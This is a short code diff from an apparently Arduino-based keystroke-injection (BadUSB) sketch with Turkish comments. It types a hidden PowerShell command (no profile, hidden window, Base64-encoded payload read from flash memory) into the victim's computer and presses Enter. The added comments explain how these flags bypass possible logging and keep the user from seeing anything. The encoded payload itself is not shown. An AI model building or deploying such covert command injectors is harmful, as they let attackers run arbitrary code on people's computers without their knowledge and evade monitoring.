@@ -60,9 +60,9 @@ void setup() {
   delay(3500);
 
   // Flash bellekteki (PROGMEM) Base64 komutunu okuyup çalıştırır
-  typeStringTR("powershell -noP -sta -w 1 -enc ");
-  for (unsigned int i = 0; i < sizeof(b64) - 1; i++) {
-    typeCharTR((char)pgm_read_byte_near(b64 + i));
+  typeStringTR("powershell -noP -sta -w 1 -enc ");                                // Sırasıyla (-noP): Profil dosyasını yüklemeden başlar ve olası izleme/loglama ayarlarını atlar   
+  for (unsigned int i = 0; i < sizeof(b64) - 1; i++) {                            // (-sta): Single-threaded aparment modu, bazı COM nesneleri ve UI otomasyonu için gerekli
+    typeCharTR((char)pgm_read_byte_near(b64 + i));                                // (-w 1): PowerShell penceresini gizler, kullanıcı hiçbirşey görmez 
   }
   pressEnter();
 
